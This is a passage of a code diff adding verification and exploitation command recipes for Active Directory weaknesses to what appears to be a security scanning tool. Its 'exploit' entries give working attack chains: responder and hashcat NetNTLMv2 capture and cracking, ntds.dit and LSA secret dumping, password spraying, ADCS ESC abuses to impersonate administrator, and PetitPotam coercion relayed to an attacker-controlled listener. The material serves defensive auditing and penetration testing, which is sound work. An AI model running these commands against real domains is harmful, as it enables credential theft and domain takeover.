+                "Read the NetBIOS over TCP/IP setting of each adapter. 0 or 1 means NetBIOS "
+                "name queries are still broadcast; 2 means they are off.",
+                "Get-CimInstance -ClassName Win32_NetworkAdapterConfiguration -Filter "
+                "'IPEnabled=True' | Select-Object Description, TcpipNetbiosOptions",
+            ),
+            _vl(
+                "From a machine on the same segment, listen without answering. Every LLMNR "
+                "or NBT-NS request it reports is one a poisoner could answer.",
+                "responder -I <interface> -A",
+            ),
+        ),
+        "exploit": (
+            _xl(
+                "Answer the name-resolution requests on the segment and capture the "
+                "NetNTLMv2 responses of the hosts that authenticate.",
+                "responder -I <interface>",
+            ),
+            _xl(
+                "Crack the captured NetNTLMv2 responses offline with hashcat mode 5600.",
+                "hashcat -m 5600 netntlmv2.hashes <wordlist>",
+            ),
+        ),
+        "references": (
+            _recipe(
+                "LLMNR, NBT-NS and mDNS spoofing",
+                "ad/movement/mitm-and-coerced-authentications/llmnr-nbtns-mdns-spoofing",
+            ),
+        ),
     },
     "asreproasting": {
         "verify": (
@@ -9268,9 +8374,10 @@ _VERIFICATION_OVERLAYS: dict[str, dict[str, Any]] = {
         ),
         "exploit": (
             _xl(
-                "Request a service ticket to {target} as {impersonated_user}. Use one "
-                "of the services listed in msDS-AllowedToDelegateTo; the file-sharing "
-                "service is shown.",
+                "With protocol transition (the TrustedToAuthForDelegation flag), request "
+                "a service ticket to {target} as {impersonated_user} directly. Use one of "
+                "the services listed in msDS-AllowedToDelegateTo; the file-sharing service "
+                "is shown.",
                 "impacket-getST -k -dc-ip {dc_ip} -spn cifs/{target_hostname} "
                 "-impersonate {impersonated_user} '{domain}/{executing_principal}:<password>'",
             ),
@@ -9279,6 +8386,32 @@ _VERIFICATION_OVERLAYS: dict[str, dict[str, Any]] = {
                 "shares as {impersonated_user}.",
                 "KRB5CCNAME=<saved_ticket>.ccache impacket-smbclient -k -no-pass "
                 "{target_hostname}",
+            ),
+            _xl(
+                "Without protocol transition (Kerberos only), the direct chain is refused, "
+                "so first get a computer account you control (machine-account quota).",
+                "impacket-addcomputer -dc-ip {dc_ip} -computer-name '<new_computer>$' "
+                "-computer-pass '<new_password>' '{domain}/{executing_principal}:<password>'",
+            ),
+            _xl(
+                "Grant that account resource-based delegation on the delegating account "
+                "itself, writing its msDS-AllowedToActOnBehalfOfOtherIdentity.",
+                "impacket-rbcd -dc-ip {dc_ip} -delegate-to '{source_identity}' "
+                "-delegate-from '<new_computer>$' -action write '{domain}/{executing_principal}:<password>'",
+            ),
+            _xl(
+                "In the first hop, as that account, obtain a forwardable ticket of "
+                "{impersonated_user} to the delegating account's own service.",
+                "impacket-getST -dc-ip {dc_ip} -spn 'cifs/{source_hostname}' "
+                "-impersonate '{impersonated_user}' '{domain}/<new_computer>$:<new_password>'",
+            ),
+            _xl(
+                "In the second hop, as the delegating account, use that forwardable ticket "
+                "as the additional ticket to reach the delegated service on {target_hostname}.",
+                "impacket-getST -dc-ip {dc_ip} -spn 'cifs/{target_hostname}' "
+                "-impersonate '{impersonated_user}' "
+                "-additional-ticket '<forwardable_ticket>.ccache' "
+                "'{domain}/{source_identity}:<password>'",
             ),
         ),
         "references": (
@@ -9413,6 +8546,2442 @@ _VERIFICATION_OVERLAYS: dict[str, dict[str, Any]] = {
         ),
         "references": (_recipe("Shadow Credentials", "ad/movement/kerberos/shadow-credentials"),),
     },
+    "gpppassword": {
+        "verify": (
+            _vw(
+                (
+                    "Enumerate SYSVOL for leftover GPP files carrying a cpassword attribute: any "
+                    "match means a credential is still exposed."
+                ),
+                (
+                    "Get-ChildItem \\\\{domain}\\SYSVOL -Recurse -Include "
+                    "Groups.xml,Services.xml,ScheduledTasks.xml,DataSources.xml,Printers.xml,Drives.xml "
+                    "-ErrorAction SilentlyContinue | Select-String cpassword"
+                ),
+            ),
+            _vw(
+                "Confirm MS14-025 is applied so no NEW GPP password can be created.",
+                "Get-HotFix -Id KB2962486 -ErrorAction SilentlyContinue",
+            ),
+            _vl(
+                (
+                    "Read-only SYSVOL scan for GPP files carrying a cpassword attribute, no "
+                    "decryption performed."
+                ),
+                "nxc smb {dc_ip} -u <user> -p <password> -M gpp_password",
+            ),
+        ),
+        "exploit": (
+            _xl(
+                (
+                    "Find and pull GPP XML files from SYSVOL (normally requires an authenticated "
+                    "domain user; an unauthenticated null/guest SMB session can expose it too)"
+                ),
+                "nxc smb {dc_ip} -u <user> -p <password> -M gpp_password",
+            ),
+            _xl(
+                (
+                    "To do it by hand, browse the policy folders under \\\\{domain}\\SYSVOL\\{domain}\\Policies "
+                    "for Groups.xml, Services.xml, ScheduledTasks.xml, DataSources.xml, Printers.xml "
+                    "and Drives.xml, read the cpassword attribute, then decrypt it with the published "
+                    "GPP AES key."
+                ),
+                "gpp-decrypt <cpassword_blob>",
+            ),
+        ),
+        "references": (
+            {
+                "title": "The Hacker Recipes: Group Policy Preferences",
+                "url": "https://www.thehacker.recipes/ad/movement/credentials/dumping/group-policy-preferences",
+            },
+        ),
+    },
+    "passwordinshare": {
+        "verify": (
+            _vw(
+                (
+                    "List who currently holds read on the share and on the underlying folder, and "
+                    "confirm the credential-less grantees ADscan reported are gone."
+                ),
+                (
+                    "Get-SmbShareAccess -Name <ShareName>\n"
+                    "Get-Acl \"<SharePath>\" | Format-List"
+                ),
+            ),
+            _vw(
+                "Confirm the null-session policy is hardened.",
+                (
+                    "Get-ItemProperty -Path "
+                    "'HKLM:\\SYSTEM\\CurrentControlSet\\Services\\LanmanServer\\Parameters' -Name "
+                    "RestrictNullSessAccess,NullSessionShares"
+                ),
+            ),
+            _vl(
+                (
+                    "Read-only confirmation that the file is no longer reachable with no "
+                    "credential."
+                ),
+                "smbclient -N //{dc_ip}/<share> -c 'get <path>'",
+            ),
+        ),
+        "exploit": (
+            _xl(
+                "Hunt shares for files that look like they carry credentials.",
+                (
+                    "nxc smb {dc_ip} -u <user> -p <password> -M spider_plus --pattern "
+                    "'*pass*,*cred*,*.kdbx,*.config,*.xml'"
+                ),
+            ),
+            _xl(
+                "Where an unauthenticated null or guest session is allowed, list the share without credentials.",
+                "smbclient -N //{dc_ip}/<share>",
+            ),
+            _xl(
+                "Read a matching file directly once it is located.",
+                "smbclient //{dc_ip}/<share> -c 'get <path>'",
+            ),
+        ),
+        "references": (
+            {
+                "title": "The Hacker Recipes: Dumping",
+                "url": "https://www.thehacker.recipes/ad/movement/credentials/dumping",
+            },
+        ),
+    },
+    "backupoperatorescalation": {
+        "verify": (
+            _vw(
+                (
+                    "List who holds Backup Operators (recurse to catch nested groups) and confirm "
+                    "the principal actually carries SeBackupPrivilege on a DC."
+                ),
+                (
+                    "Get-ADGroupMember -Identity 'Backup Operators' -Recursive |\n"
+                    "  Select-Object name, objectClass, distinguishedName"
+                ),
+            ),
+            _vw(
+                "On the domain controller, check the effective privilege token.",
+                "whoami /priv | findstr SeBackupPrivilege",
+            ),
+            _vw(
+                "Inspect the group object directly if needed.",
+                "Get-ADGroup -Identity 'Backup Operators' -Properties Members",
+            ),
+            _vl(
+                (
+                    "Read-only enumeration of Backup Operators membership over LDAP, no privilege "
+                    "exercised."
+                ),
+                "nxc ldap {dc_ip} -u <user> -p <password> --groups 'Backup Operators'",
+            ),
+        ),
+        "exploit": (
+            _xl(
+                (
+                    "Route 1 - remote registry hive dump (recover local SAM + LSA secrets, incl. "
+                    "the DC machine-account key)"
+                ),
+                "nxc smb {dc_ip} -u <user> -p <password> --sam --lsa",
+            ),
+            _xl(
+                "The same remote dump, authenticating with Kerberos only.",
+                "impacket-secretsdump -k -no-pass {domain}/<user>@{dc_fqdn}",
+            ),
+            _xw(
+                (
+                    "Route 2 reads ntds.dit through a shadow copy. On the DC, SeBackupPrivilege lets "
+                    "the account copy files past their ACL. The diskshadow script file creates a "
+                    "shadow copy of the system volume and exposes it as a drive letter."
+                ),
+                (
+                    "diskshadow /s shadow.txt\n"
+                    "robocopy <shadow_drive>:\\Windows\\NTDS . ntds.dit /b\n"
+                    "reg save HKLM\\SYSTEM SYSTEM"
+                ),
+            ),
+            _xl(
+                "Extract every domain hash offline from the copied files.",
+                "impacket-secretsdump -ntds ntds.dit -system SYSTEM LOCAL",
+            ),
+        ),
+        "references": (
+            {
+                "title": "The Hacker Recipes: NTDS",
+                "url": "https://www.thehacker.recipes/ad/movement/credentials/dumping/ntds",
+            },
+        ),
+    },
+    "passwordspray": {
+        "verify": (
+            _vw(
+                (
+                    "Read the lockout policy so you know the spray window the attacker must stay "
+                    "under."
+                ),
+                (
+                    "Get-ADDefaultDomainPasswordPolicy | Select-Object LockoutThreshold, "
+                    "LockoutObservationWindow, LockoutDuration"
+                ),
+            ),
+            _vw(
+                "Check for fine-grained password policies that override the default.",
+                "Get-ADFineGrainedPasswordPolicy -Filter *",
+            ),
+            _vw(
+                (
+                    "Review failed-logon events for the spray signature (many distinct accounts, "
+                    "one source, one password, short window)"
+                ),
+                (
+                    "Get-WinEvent -FilterHashtable @{LogName='Security';Id=4625} -MaxEvents 200 |\n"
+                    "  Select-Object TimeCreated, @{n='Account';e={$_.Properties[5].Value}}, "
+                    "@{n='Source';e={$_.Properties[19].Value}}"
+                ),
+            ),
+            _vl(
+                (
+                    "Read-only: pull the domain password and lockout policy so you know the safe "
+                    "spray window before testing anything."
+                ),
+                "nxc smb {dc_ip} -u <user> -p <password> --pass-pol",
+            ),
+        ),
+        "exploit": (
+            _xl(
+                (
+                    "Spray ONE password across a username list. Space the rounds under the domain "
+                    "lockout threshold/observation window so no account locks. Kerberos pre-auth "
+                    "spray (quieter, AES-friendly, only an AS-REQ per user)"
+                ),
+                "kerbrute passwordspray -d {domain} --dc {dc_ip} users.txt 'Season2024!'",
+            ),
+            _xl(
+                "(or over SMB, continuing past the first hit)",
+                "nxc smb {dc_ip} -u users.txt -p 'Season2024!' --continue-on-success",
+            ),
+        ),
+        "references": (
+            {
+                "title": "The Hacker Recipes: Spraying",
+                "url": "https://www.thehacker.recipes/ad/movement/credentials/spraying",
+            },
+        ),
+    },
+    "useraspass": {
+        "verify": (
+            _vw(
+                "Read the lockout policy so you know the window a spray must stay under.",
+                (
+                    "Get-ADDefaultDomainPasswordPolicy | Select-Object LockoutThreshold, "
+                    "LockoutObservationWindow, LockoutDuration"
+                ),
+            ),
+            _vw(
+                (
+                    "Surface the likely stale/service accounts this pattern tends to hide on, for "
+                    "a targeted credential audit."
+                ),
+                (
+                    "Get-ADUser -Filter {Enabled -eq $true} -Properties PasswordLastSet, "
+                    "ServicePrincipalName |\n"
+                    "  Select-Object SamAccountName, PasswordLastSet, ServicePrincipalName"
+                ),
+            ),
+            _vw(
+                (
+                    "Review failed-logon events for the spray signature (many distinct accounts, "
+                    "one source, one observation window)"
+                ),
+                "Get-WinEvent -FilterHashtable @{LogName='Security';Id=4625} -MaxEvents 200",
+            ),
+            _vl(
+                (
+                    "Read-only confirmation that each account's name is NOT accepted as its "
+                    "password (--no-bruteforce tests user == pass only)"
+                ),
+                "nxc smb {dc_ip} -u users.txt -p users.txt --no-bruteforce",
+            ),
+        ),
+        "exploit": (
+            _xl(
+                (
+                    "Try each account's own name as its password (user == pass) across the whole "
+                    "user list. --no-bruteforce pairs line N of -u with line N of -p, so each "
+                    "account is tested only with its own name (one attempt per account). Space the "
+                    "rounds under the domain lockout threshold/observation window so no account "
+                    "locks."
+                ),
+                (
+                    "nxc smb {dc_ip} -u users.txt -p users.txt --no-bruteforce "
+                    "--continue-on-success"
+                ),
+            ),
+            _xl(
+                "(quieter Kerberos pre-auth variant, only an AS-REQ per user)",
+                "kerbrute bruteuser -d {domain} --dc {dc_ip} --user-as-pass users.txt",
+            ),
+        ),
+        "references": (
+            {
+                "title": "The Hacker Recipes: Spraying",
+                "url": "https://www.thehacker.recipes/ad/movement/credentials/spraying",
+            },
+        ),
+    },
+    "userdescription": {
+        "verify": (
+            _vw(
+                (
+                    "Enumerate accounts carrying a description or info value and review each for "
+                    "anything password-shaped."
+                ),
+                (
+                    "Get-ADUser -Filter {Description -like \"*\"} -Properties Description, info |\n"
+                    "  Select-Object SamAccountName, Description, info"
+                ),
+            ),
+            _vl(
+                (
+                    "Read-only read of the description/info attributes, no authentication attempt "
+                    "made against recovered values."
+                ),
+                "nxc ldap {dc_ip} -u <user> -p <password> -M user-desc",
+            ),
+        ),
+        "exploit": (
+            _xl(
+                (
+                    "Read the description/info attribute of every account over LDAP and look for "
+                    "anything password-shaped."
+                ),
+                "nxc ldap {dc_ip} -u <user> -p <password> -M user-desc",
+            ),
+            _xl(
+                "(or a raw LDAP read of the same attributes)",
+                (
+                    "ldapsearch -x -H ldap://{dc_ip} -b \"<baseDN>\" \"(description=*)\" "
+                    "sAMAccountName description info"
+                ),
+            ),
+            _xl(
+                "Then authenticate with any recovered value to confirm it works.",
+                "nxc smb {dc_ip} -u <recovered_user> -p <recovered_pass>",
+            ),
+        ),
+        "references": (
+            {
+                "title": "The Hacker Recipes: LDAP",
+                "url": "https://www.thehacker.recipes/ad/recon/ldap",
+            },
+        ),
+    },
+    "adcsesc9": {
+        "verify": (
+            _vw(
+                (
+                    "Confirm {template} sets CT_FLAG_NO_SECURITY_EXTENSION (0x80000 in "
+                    "msPKI-Enrollment-Flag) and grants client authentication."
+                ),
+                (
+                    "$cfg = (Get-ADRootDSE).configurationNamingContext\n"
+                    "Get-ADObject -LDAPFilter '(cn={template_name})' -SearchBase \"CN=Certificate "
+                    "Templates,CN=Public Key Services,CN=Services,$cfg\" -Properties "
+                    "msPKI-Enrollment-Flag, pKIExtendedKeyUsage |\n"
+                    "  Format-List cn, msPKI-Enrollment-Flag, pKIExtendedKeyUsage"
+                ),
+            ),
+            _vw(
+                "Confirm StrongCertificateBindingEnforcement is enforced on DCs (KB5014754)",
+                (
+                    "Get-ItemProperty 'HKLM:\\SYSTEM\\CurrentControlSet\\Services\\Kdc' -Name "
+                    "StrongCertificateBindingEnforcement"
+                ),
+            ),
+            _vl(
+                (
+                    "Read-only ADCS enumeration; confirm {template} is flagged ESC9 (no "
+                    "certificate requested)"
+                ),
+                (
+                    "certipy find -u <user>@{domain} -p <password> -dc-ip {dc_ip} -vulnerable "
+                    "-stdout"
+                ),
+            ),
+        ),
+        "exploit": (
+            _xl(
+                "Enumerate ADCS and confirm the NO_SECURITY_EXTENSION template.",
+                (
+                    "certipy find -u {executing_principal}@{domain} -p <password> -dc-ip {dc_ip} "
+                    "-vulnerable -stdout"
+                ),
+            ),
+            _xl(
+                "With control of a victim UPN, enroll and authenticate as the victim.",
+                (
+                    "certipy req -u {executing_principal}@{domain} -p <password> -dc-ip {dc_ip} "
+                    "-ca <ca_name> -template {template_name}\n"
+                    "certipy auth -pfx <victim>.pfx -dc-ip {dc_ip}"
+                ),
+            ),
+        ),
+        "references": (
+            {
+                "title": "The Hacker Recipes: Certificate Templates",
+                "url": "https://www.thehacker.recipes/ad/movement/adcs/certificate-templates",
+            },
+        ),
+    },
+    "adcsesc10": {
+        "verify": (
+            _vw(
+                (
+                    "Confirm the DC uses weak certificate mapping: the UPN mapping method is "
+                    "enabled and strong binding is not enforced. "
+                    "StrongCertificateBindingEnforcement should be 2 (Full); "
+                    "CertificateMappingMethods should not enable weak UPN/email mapping."
+                ),
+                (
+                    "Get-ItemProperty 'HKLM:\\SYSTEM\\CurrentControlSet\\Services\\Kdc' -Name "
+                    "StrongCertificateBindingEnforcement\n"
+                    "Get-ItemProperty "
+                    "'HKLM:\\SYSTEM\\CurrentControlSet\\Control\\SecurityProviders\\SCHANNEL' -Name "
+                    "CertificateMappingMethods"
+                ),
+            ),
+            _vl(
+                "Read-only ADCS enumeration reports the DC mapping weakness (nothing changed)",
+                (
+                    "certipy find -u <user>@{domain} -p <password> -dc-ip {dc_ip} -vulnerable "
+                    "-stdout"
+                ),
+            ),
+        ),
+        "exploit": (
+            _xl(
+                "Enumerate ADCS and DC mapping configuration.",
+                (
+                    "certipy find -u {executing_principal}@{domain} -p <password> -dc-ip {dc_ip} "
+                    "-vulnerable -stdout"
+                ),
+            ),
+            _xl(
+                "After setting the victim UPN, enroll and authenticate as the victim.",
+                (
+                    "certipy req -u {executing_principal}@{domain} -p <password> -dc-ip {dc_ip} "
+                    "-ca <ca_name> -template {template_name}\n"
+                    "certipy auth -pfx <victim>.pfx -dc-ip {dc_ip}"
+                ),
+            ),
+        ),
+        "references": (
+            {
+                "title": "The Hacker Recipes: Certificate Templates",
+                "url": "https://www.thehacker.recipes/ad/movement/adcs/certificate-templates",
+            },
+        ),
+    },
+    "adcsesc11": {
+        "verify": (
+            _vw(
+                (
+                    "Confirm the CA enforces RPC encryption for enrollment requests: the "
+                    "IF_ENFORCEENCRYPTICERTREQUEST interface flag should be set. If the flag is "
+                    "absent, the ICPR endpoint accepts relayed, unencrypted requests."
+                ),
+                (
+                    "certutil -config '<ca_host>\\<ca_name>' -getreg CA\\InterfaceFlags |\n"
+                    "  Select-String -Pattern 'ENFORCEENCRYPTICERTREQUEST'"
+                ),
+            ),
+            _vl(
+                (
+                    "Read-only ADCS enumeration reports the ICPR encryption state under the CA (no "
+                    "relay performed)"
+                ),
+                (
+                    "certipy find -u <user>@{domain} -p <password> -dc-ip {dc_ip} -vulnerable "
+                    "-stdout"
+                ),
+            ),
+        ),
+        "exploit": (
+            _xl(
+                "Confirm the CA RPC endpoint accepts unencrypted requests (ESC11)",
+                (
+                    "certipy find -u <user>@{domain} -p <password> -dc-ip {dc_ip} -vulnerable "
+                    "-stdout"
+                ),
+            ),
+            _xl(
+                "Relay coerced authentication to the CA RPC (ICPR) endpoint.",
+                (
+                    "ntlmrelayx.py -t rpc://<ca_host> -rpc-mode ICPR -icpr-ca-name <ca_name> "
+                    "-smb2support\n"
+                    "coercer coerce -u <user> -p <password> -t {dc_ip} -l <attacker_ip>\n"
+                    "certipy auth -pfx dc.pfx -dc-ip {dc_ip}"
+                ),
+            ),
+        ),
+        "references": (
+            {
+                "title": "The Hacker Recipes: Unsigned Endpoints",
+                "url": "https://www.thehacker.recipes/ad/movement/adcs/unsigned-endpoints",
+            },
+        ),
+    },
+    "adcsesc13": {
+        "verify": (
+            _vw(
+                (
+                    "Find issuance-policy OIDs that are linked to a group, then confirm {template} "
+                    "references one. Then confirm {template}'s msPKI-Certificate-Policy references "
+                    "that OID."
+                ),
+                (
+                    "$cfg = (Get-ADRootDSE).configurationNamingContext\n"
+                    "Get-ADObject -SearchBase \"CN=OID,CN=Public Key Services,CN=Services,$cfg\" "
+                    "-LDAPFilter '(msDS-OIDToGroupLink=*)' -Properties msPKI-Cert-Template-OID, "
+                    "msDS-OIDToGroupLink |\n"
+                    "  Format-List cn, msPKI-Cert-Template-OID, msDS-OIDToGroupLink"
+                ),
+            ),
+            _vl(
+                (
+                    "Read-only ADCS enumeration; confirm the OID-to-group linkage on {template} "
+                    "(no certificate requested)"
+                ),
+                (
+                    "certipy find -u <user>@{domain} -p <password> -dc-ip {dc_ip} -vulnerable "
+                    "-stdout"
+                ),
+            ),
+        ),
+        "exploit": (
+            _xl(
+                "Enumerate ADCS and confirm the OID-to-group link on the template.",
+                (
+                    "certipy find -u {executing_principal}@{domain} -p <password> -dc-ip {dc_ip} "
+                    "-vulnerable -stdout"
+                ),
+            ),
+            _xl(
+                (
+                    "Enroll from the ESC13 template, then PKINIT to get a TGT carrying the linked "
+                    "group SID."
+                ),
+                (
+                    "certipy req -u {executing_principal}@{domain} -p <password> -dc-ip {dc_ip} "
+                    "-ca <ca_name> -template {template_name}\n"
+                    "certipy auth -pfx {executing_principal}.pfx -dc-ip {dc_ip}"
+                ),
+            ),
+        ),
+        "references": (
+            {
+                "title": "The Hacker Recipes: Certificate Templates",
+                "url": "https://www.thehacker.recipes/ad/movement/adcs/certificate-templates",
+            },
+        ),
+    },
+    "adcsesc14": {
+        "verify": (
+            _vw(
+                (
+                    "List the accounts carrying an explicit certificate mapping and check each "
+                    "value for a weak form. Weak forms (subject-only, issuer-subject, email) are "
+                    "exploitable; only X509:<SKI> or the SID extension are strong."
+                ),
+                (
+                    "Get-ADObject -LDAPFilter '(altSecurityIdentities=*)' -Properties "
+                    "altSecurityIdentities |\n"
+                    "  Format-List Name, altSecurityIdentities"
+                ),
+            ),
+            _vl(
+                (
+                    "Read-only ADCS enumeration that lists the ESC14 exposure without requesting a "
+                    "certificate."
+                ),
+                (
+                    "certipy find -u <user>@{domain} -p <password> -dc-ip {dc_ip} -vulnerable "
+                    "-stdout"
+                ),
+            ),
+        ),
+        "exploit": (
+            _xl(
+                (
+                    "Enumerate ADCS and confirm the SAN-mapping template + weak "
+                    "altSecurityIdentities."
+                ),
+                (
+                    "certipy find -u {executing_principal}@{domain} -p <password> -dc-ip {dc_ip} "
+                    "-vulnerable -stdout"
+                ),
+            ),
+            _xl(
+                (
+                    "Where the victim has (or can be given) a weak altSecurityIdentities mapping, "
+                    "enroll and authenticate as the victim."
+                ),
+                (
+                    "certipy req -u {executing_principal}@{domain} -p <password> -dc-ip {dc_ip} "
+                    "-ca <ca_name> -template {template_name}\n"
+                    "certipy auth -pfx {target_identity}.pfx -dc-ip {dc_ip}"
+                ),
+            ),
+        ),
+        "references": (
+            {
+                "title": "The Hacker Recipes: Certificate Templates",
+                "url": "https://www.thehacker.recipes/ad/movement/adcs/certificate-templates",
+            },
+        ),
+    },
+    "adcsesc15": {
+        "verify": (
+            _vw(
+                (
+                    "Confirm {template} is schema version 1 and allows the enrollee to supply the "
+                    "subject. Schema-Version 1 plus the ENROLLEE_SUPPLIES_SUBJECT bit (0x1) is the "
+                    "EKUwu condition."
+                ),
+                (
+                    "$cfg = (Get-ADRootDSE).configurationNamingContext\n"
+                    "Get-ADObject -LDAPFilter '(cn={template_name})' -SearchBase \"CN=Certificate "
+                    "Templates,CN=Public Key Services,CN=Services,$cfg\" -Properties "
+                    "msPKI-Template-Schema-Version, msPKI-Certificate-Name-Flag |\n"
+                    "  Format-List cn, msPKI-Template-Schema-Version, msPKI-Certificate-Name-Flag"
+                ),
+            ),
+            _vl(
+                (
+                    "Read-only ADCS enumeration; confirm {template} is flagged ESC15 (no "
+                    "certificate requested)"
+                ),
+                (
+                    "certipy find -u <user>@{domain} -p <password> -dc-ip {dc_ip} -vulnerable "
+                    "-stdout"
+                ),
+            ),
+        ),
+        "exploit": (
+            _xl(
+                "Enumerate ADCS and confirm the V1 enrollee-supplies-subject template.",
+                (
+                    "certipy find -u {executing_principal}@{domain} -p <password> -dc-ip {dc_ip} "
+                    "-vulnerable -stdout"
+                ),
+            ),
+            _xl(
+                (
+                    "Method A (Schannel / Pass-the-Certificate). Request a certificate that injects "
+                    "the Client Authentication application policy and the victim's UPN, then bind to "
+                    "LDAPS with it and perform the LDAP takeover (e.g. grant DCSync)."
+                ),
+                (
+                    "certipy req -u {executing_principal}@{domain} -p <password> -dc-ip {dc_ip} "
+                    "-ca <ca_name> -template {template_name} -upn administrator@{domain} "
+                    "-application-policies 'Client Authentication'\n"
+                    "passthecert.py -action modify_user -crt administrator.crt -key "
+                    "administrator.key -domain {domain} -dc-ip {dc_ip} -target administrator "
+                    "-elevate"
+                ),
+            ),
+            _xl(
+                (
+                    "Method B (on-behalf-of enrollment agent). Request an enrollment-agent cert, "
+                    "use it to enroll on behalf of the victim, then PKINIT."
+                ),
+                (
+                    "certipy req -u {executing_principal}@{domain} -p <password> -dc-ip {dc_ip} "
+                    "-ca <ca_name> -template {template_name} -application-policies 'Certificate Request "
+                    "Agent'\n"
+                    "certipy req -u {executing_principal}@{domain} -p <password> -dc-ip {dc_ip} "
+                    "-ca <ca_name> -template User -on-behalf-of '{domain}\\administrator' -pfx "
+                    "{executing_principal}.pfx\n"
+                    "certipy auth -pfx administrator.pfx -dc-ip {dc_ip}"
+                ),
+            ),
+        ),
+        "references": (
+            {
+                "title": "The Hacker Recipes: Certificate Templates",
+                "url": "https://www.thehacker.recipes/ad/movement/adcs/certificate-templates",
+            },
+        ),
+    },
+    "adcsesc16": {
+        "verify": (
+            _vw(
+                (
+                    "Confirm whether the CA suppresses the SID security extension, which the OID "
+                    "1.3.6.1.4.1.311.25.2 in DisableExtensionList does. Run the command against "
+                    "the CA. A match means every issued certificate lacks the strong SID binding."
+                ),
+                (
+                    "certutil -config '<ca_host>\\<ca_name>' -getreg CA\\DisableExtensionList |\n"
+                    "  Select-String -Pattern '1.3.6.1.4.1.311.25.2'"
+                ),
+            ),
+            _vl(
+                (
+                    "Read-only ADCS enumeration reports the CA-wide missing SID extension (no "
+                    "certificate requested)"
+                ),
+                (
+                    "certipy find -u <user>@{domain} -p <password> -dc-ip {dc_ip} -vulnerable "
+                    "-stdout"
+                ),
+            ),
+        ),
+        "exploit": (
+            _xl(
+                "Enumerate ADCS; ESC16 is reported as a CA-wide missing SID extension.",
+                (
+                    "certipy find -u {executing_principal}@{domain} -p <password> -dc-ip {dc_ip} "
+                    "-vulnerable -stdout"
+                ),
+            ),
+            _xl(
+                "With a controllable/weak-mapped victim, enroll and authenticate as them.",
+                (
+                    "certipy req -u {executing_principal}@{domain} -p <password> -dc-ip {dc_ip} "
+                    "-ca <ca_name> -template {template_name}\n"
+                    "certipy auth -pfx <victim>.pfx -dc-ip {dc_ip}"
+                ),
+            ),
+        ),
+        "references": (
+            {
+                "title": "The Hacker Recipes: Certificate Authorities",
+                "url": "https://www.thehacker.recipes/ad/movement/adcs/certificate-authorities",
+            },
+        ),
+    },
+    "adcsesc17": {
+        "verify": (
+            _vw(
+                (
+                    "Confirm {template} grants Server Authentication and is enrollable by a "
+                    "non-Tier-0 principal with subject control. Then review the template "
+                    "enrollment ACL for over-broad rights."
+                ),
+                (
+                    "certutil -v -template {template_name} |\n"
+                    "  Select-String -Pattern 'Server Authentication', '1.3.6.1.5.5.7.3.1', "
+                    "'ENROLLEE_SUPPLIES_SUBJECT', 'msPKI-Enrollment-Flag'"
+                ),
+            ),
+            _vl(
+                (
+                    "Read-only ADCS enumeration; confirm {template} exposes a server-auth "
+                    "enrollment surface (no certificate requested)"
+                ),
+                (
+                    "certipy find -u <user>@{domain} -p <password> -dc-ip {dc_ip} -vulnerable "
+                    "-stdout"
+                ),
+            ),
+        ),
+        "exploit": (
+            _xl(
+                "Enumerate ADCS and confirm the server-auth template is enrollable.",
+                (
+                    "certipy find -u {executing_principal}@{domain} -p <password> -dc-ip {dc_ip} "
+                    "-vulnerable -stdout"
+                ),
+            ),
+            _xl(
+                (
+                    "Request a server-auth cert for a target service identity. The issued cert is "
+                    "then used to impersonate the service / stand up a rogue TLS endpoint "
+                    "(out-of-band)."
+                ),
+                (
+                    "certipy req -u {executing_principal}@{domain} -p <password> -dc-ip {dc_ip} "
+                    "-ca <ca_name> -template {template_name}"
+                ),
+            ),
+        ),
+        "references": (
+            {
+                "title": "The Hacker Recipes: Certificate Templates",
+                "url": "https://www.thehacker.recipes/ad/movement/adcs/certificate-templates",
+            },
+        ),
+    },
+    "certighost": {
+        "verify": (
+            _vw(
+                (
+                    "Confirm the certificate authority has the chase fallback enabled and whether "
+                    "its host carries the July 2026 update. Run on or against the CA host. "
+                    "EDITF_ENABLECHASECLIENTDC present means the fallback is on."
+                ),
+                (
+                    "certutil -getreg policy\\EditFlags\n"
+                    "Get-HotFix | Sort-Object InstalledOn -Descending | Select-Object -First 5"
+                ),
+            ),
+            _vl(
+                (
+                    "Read-only ADCS enumeration that reads the CA EditFlags (no certificate "
+                    "requested)"
+                ),
+                "certipy find -u <user>@{domain} -p <password> -dc-ip {dc_ip} -stdout",
+            ),
+        ),
+        "exploit": (
+            _xw(
+                (
+                    "Read-only confirmation on the CA host, with no certificate requested. "
+                    "EDITF_ENABLECHASECLIENTDC in the policy flags means the chase fallback is on. "
+                    "Exploitation, kept for lab use, injects the cdc and rmd request attributes so "
+                    "the CA chases an attacker host acting as a DC, then uses PKINIT to reach "
+                    "DCSync. The public proof of concept is linked in the references."
+                ),
+                "certutil -getreg policy\\EditFlags",
+            ),
+        ),
+        "references": (
+            {
+                "title": "Certighost",
+                "url": "https://kudelskisecurity.com/research/certighost",
+            },
+        ),
+    },
+    "petitpotam": {
+        "verify": (
+            _vw(
+                (
+                    "Confirm the EFS RPC service is reachable and whether the coercion patch "
+                    "(KB5005413 guidance) and NTLM relay mitigations are in place. Check the EFS "
+                    "service state and that the RPC filter is deployed."
+                ),
+                (
+                    "Get-Service EFS\n"
+                    "netsh rpc filter show filter"
+                ),
+            ),
+            _vw(
+                (
+                    "Confirm SMB signing / LDAP channel binding so relayed authentication is "
+                    "rejected."
+                ),
+                "Get-SmbServerConfiguration | Select-Object RequireSecuritySignature",
+            ),
+            _vl(
+                (
+                    "Enumerate the coercion methods the target still exposes (a dry-run that does "
+                    "not complete a relay)"
+                ),
+                "coercer scan -u <user> -p <password> -t {target_hostname} -l <attacker_ip>",
+            ),
+        ),
+        "exploit": (
+            _xl(
+                "Coerce the target over MS-EFSRPC to authenticate to your listener.",
+                (
+                    "coercer coerce -u <user> -p <password> -t {target_hostname} -l <attacker_ip> "
+                    "--filter-method-name EfsRpc"
+                ),
+            ),
+            _xl(
+                "The same coercion with the standalone proof of concept.",
+                "petitpotam.py -u <user> -p <password> <attacker_ip> {target_hostname}",
+            ),
+            _xl(
+                (
+                    "Pair with a relay to ADCS web enrollment (ESC8) to obtain a cert as the "
+                    "victim machine."
+                ),
+                (
+                    "ntlmrelayx.py -t http://<ca_host>/certsrv/certfnsh.asp -smb2support --adcs "
+                    "--template DomainController"
+                ),
+            ),
+        ),
+        "references": (
+            {
+                "title": "The Hacker Recipes: Ms Efsr",
+                "url": "https://www.thehacker.recipes/ad/movement/mitm-and-coerced-authentications/ms-efsr",
+            },
+        ),
+    },
+    "printerbug": {
+        "verify": (
+            _vw(
+                (
+                    "Confirm whether the Print Spooler service is running on the target (the "
